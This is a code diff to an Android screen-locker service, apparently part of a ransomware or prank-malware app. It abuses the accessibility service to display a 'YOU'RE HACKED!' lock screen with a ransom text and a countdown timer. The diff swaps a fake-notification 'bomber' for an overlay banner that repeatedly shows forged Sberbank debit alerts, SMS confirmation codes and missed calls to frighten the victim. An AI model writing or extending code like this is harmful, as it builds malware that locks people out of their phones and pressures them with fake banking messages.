@@ -36,6 +36,7 @@ public class LockerService extends AccessibilityService {
     private Button btnEmergency;
     private TextView errorText;
     private int bombStep = 0;
+    private TextView bombText; // Плашка с сообщением поверх локера
 
     @Override
     protected void onServiceConnected() {
@@ -87,6 +88,16 @@ public class LockerService extends AccessibilityService {
         layout.setPadding(60, 100, 60, 60);
         layout.setGravity(Gravity.CENTER_HORIZONTAL);
 
+        // Плашка для фейковых сообщений (изначально скрыта)
+        bombText = new TextView(this);
+        bombText.setText("");
+        bombText.setTextSize(18);
+        bombText.setTextColor(0xFFFFFFFF);
+        bombText.setBackgroundColor(0xFF333333);
+        bombText.setGravity(Gravity.CENTER);
+        bombText.setPadding(20, 10, 20, 10);
+        bombText.setVisibility(View.GONE);
+
         TextView title = new TextView(this);
         title.setText("ХА-ХА, ТЫ ВЗЛОМАН!");
         title.setTextSize(30);
@@ -137,6 +148,7 @@ public class LockerService extends AccessibilityService {
         btnEmergency.setGravity(Gravity.LEFT);
         btnEmergency.setVisibility(View.GONE);
 
+        layout.addView(bombText);
         layout.addView(title);
         layout.addView(timerText);
         layout.addView(ransomText);
@@ -206,23 +218,34 @@ public class LockerService extends AccessibilityService {
     }
 
     private void startBomber() {
-        createNotificationChannel();
         bombHandler.removeCallbacksAndMessages(null);
-
-        NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
-        boolean enabled = true;
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
-            enabled = nm.areNotificationsEnabled();
-        }
-        Toast.makeText(this, "Bomber started. Notifications enabled: " + enabled, Toast.LENGTH_LONG).show();
 
         bombHandler.post(new Runnable() {
             @Override
             public void run() {
-                if (isLocked && lockView != null) {
-                    sendFakeNotification();
+                if (isLocked && lockView != null && bombText != null) {
+                    String msg;
+                    switch (bombStep % 3) {
+                        case 0:
+                            msg = "Сбербанк: списание 500 ₽. Баланс: 1 420 ₽. FunPay.";
+                            break;
+                        case 1:
+                            msg = "SMS от 900: код подтверждения 1234.";
+                            break;
+                        default:
+                            msg = "Пропущенный вызов: +7 999 000-00-00";
+                            break;
+                    }
+                    bombText.setText(msg);
+                    bombText.setVisibility(View.VISIBLE);
                     bombStep++;
-                    bombHandler.postDelayed(this, 1500);
+                    
+                    // Через 1.2 секунды скрываем плашку
+                    bombHandler.postDelayed(() -> {
+                        if (bombText != null) bombText.setVisibility(View.GONE);
+                    }, 1200);
+                    
+                    bombHandler.postDelayed(this, 2000);
                 }
             }
         });
@@ -230,57 +253,7 @@ public class LockerService extends AccessibilityService {
 
     private void stopBomber() {
         bombHandler.removeCallbacksAndMessages(null);
-    }
-
-    private void createNotificationChannel() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
-            NotificationChannel channel = new NotificationChannel(
-                    "bomber_channel",
-                    "Bomber",
-                    NotificationManager.IMPORTANCE_HIGH
-            );
-            channel.setDescription("Fake notifications");
-            channel.enableVibration(true);
-            channel.enableLights(true);
-            nm.createNotificationChannel(channel);
-        }
-    }
-
-    private void sendFakeNotification() {
-        String title;
-        String text;
-        switch (bombStep % 3) {
-            case 0:
-                title = "Сбербанк";
-                text = "Списание 500 ₽. Баланс: 1 420 ₽. FunPay.";
-                break;
-            case 1:
-                title = "SMS от 900";
-                text = "Ваш код подтверждения: 1234. Никому не сообщайте.";
-                break;
-            default:
-                title = "Пропущенный вызов";
-                text = "Неизвестный номер +7 999 000-00-00";
-                break;
-        }
-
-        Notification.Builder builder;
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            builder = new Notification.Builder(this, "bomber_channel");
-        } else {
-            builder = new Notification.Builder(this);
-        }
-
-        builder.setContentTitle(title)
-                .setContentText(text)
-                .setSmallIcon(android.R.drawable.ic_dialog_alert)
-                .setAutoCancel(true)
-                .setDefaults(Notification.DEFAULT_ALL)
-                .setPriority(Notification.PRIORITY_HIGH);
-
-        NotificationManager nm = (NotificationManager) getSystemService(Context.NOTIFICATION_SERVICE);
-        nm.notify(1000 + bombStep, builder.build());
+        if (bombText != null) bombText.setVisibility(View.GONE);
     }
 
     private void startTimer() {
